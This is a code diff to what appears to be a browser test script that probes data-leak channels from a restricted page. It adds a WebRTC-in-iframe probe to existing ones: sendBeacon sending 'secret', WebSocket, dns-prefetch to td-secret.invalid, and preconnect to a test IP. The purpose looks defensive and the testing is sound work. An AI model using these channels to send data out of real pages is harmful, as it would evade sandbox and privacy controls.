@@ -11,6 +11,7 @@
   }
   const log = (...a) => send("log", ["bad-exfil:", ...a]);
 
+  // Hàm này cũng được chép nguyên văn vào iframe con (`webrtc_srcdoc`): không dùng biến ngoài.
   function webrtc(ip, port) {
     const pc = new RTCPeerConnection({
       iceServers: [
@@ -45,6 +46,11 @@
       beacon: () => navigator.sendBeacon(`${base}/beacon`, "secret"),
       websocket: () => { new WebSocket(`ws://${c.ip}:${c.http}/websocket`); },
       webrtc: () => webrtc(c.ip, c),
+      webrtc_srcdoc: () => {
+        const f = document.createElement("iframe");
+        f.srcdoc = `<script>(${webrtc})(${JSON.stringify(c.ip)}, ${JSON.stringify({ udp: c.udpChild, turn: c.turn })})</` + "script>";
+        document.body.append(f);
+      },
       // Tên miền không có thật: chỉ thấy trong nhật ký mạng (--log-net-log), tìm "td-secret".
       dns: () => link("dns-prefetch", "//td-secret.invalid"),
       preconnect: () => link("preconnect", `http://${c.ip}:${c.preconnect}`),
